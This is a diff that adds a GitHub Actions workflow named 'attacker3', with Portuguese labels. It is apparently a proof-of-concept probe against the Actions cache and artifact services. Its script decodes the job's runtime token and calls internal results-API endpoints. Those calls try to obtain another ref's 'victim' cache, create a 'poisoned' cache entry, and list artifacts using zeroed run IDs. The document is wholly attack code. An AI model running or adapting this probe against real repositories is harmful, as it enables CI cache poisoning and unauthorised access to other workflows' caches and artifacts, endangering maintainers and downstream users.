@@ -1,0 +1,43 @@
+name: attacker3
+on: [push]
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: meu canario
+        run: mkdir -p meu && echo "MEU-CANARIO" > meu/x.txt
+      - uses: actions/cache@v4
+        with:
+          path: meu
+          key: meu-cache-v3-f766d8ed
+      - uses: actions/github-script@v7
+        env:
+          VIC_RUN: 50300c9c-a5c5-8af6-88b3-116d09fec6de
+          VIC_JOB: 11ee64a6-8d64-5e88-8596-daf4edd34890
+        with:
+          script: |
+            const t = process.env.ACTIONS_RUNTIME_TOKEN || '';
+            const ru = (process.env.ACTIONS_RESULTS_URL || '').replace(/\/$/, '');
+            const c = JSON.parse(Buffer.from(t.split('.')[1], 'base64url').toString());
+            const mine = String(c.scp).match(/Actions\.Results:([^:]+):(\S+)/);
+            const myRun = mine[1], myJob = mine[2];
+            const V = 'a'.repeat(64);
+            async function call(svc, method, body, label) {
+              const r = await fetch(`${ru}/twirp/github.actions.results.api.v1.${svc}/${method}`, {
+                method: 'POST',
+                headers: { Authorization: 'Bearer ' + t, 'Content-Type': 'application/json' },
+                body: JSON.stringify(body),
+              });
+              const txt = await r.text();
+              core.info(`${label} -> ${r.status} ${txt.slice(0, 240)}`);
+            }
+            core.info('=== CACHE, versao de 64 chars: a chave da VITIMA e a minha ===');
+            await call('CacheService', 'GetCacheEntryDownloadURL', { key: 'canario-cache-v2-f766d8ed', restore_keys: [], version: V }, 'cache DA VITIMA');
+            await call('CacheService', 'GetCacheEntryDownloadURL', { key: 'meu-cache-v3-f766d8ed', restore_keys: [], version: V }, 'MEU cache (controle)');
+            await call('CacheService', 'GetCacheEntryDownloadURL', { key: 'canario-cache-v2-f766d8ed', restore_keys: ['canario-'], version: V }, 'vitima por restore_keys');
+            core.info('=== escrever no cache do ref de outro, e o que GenericRead alcanca ===');
+            await call('CacheService', 'CreateCacheEntry', { key: 'envenenado-f766d8ed', version: V }, 'criar entrada no meu cache');
+            await call('ArtifactService', 'ListArtifacts', {}, 'ListArtifacts sem ids');
+            await call('ArtifactService', 'ListArtifacts', { workflow_run_backend_id: '00000000-0000-0000-0000-000000000000', workflow_job_run_backend_id: '00000000-0000-0000-0000-000000000000' }, 'ListArtifacts com GUID zero');
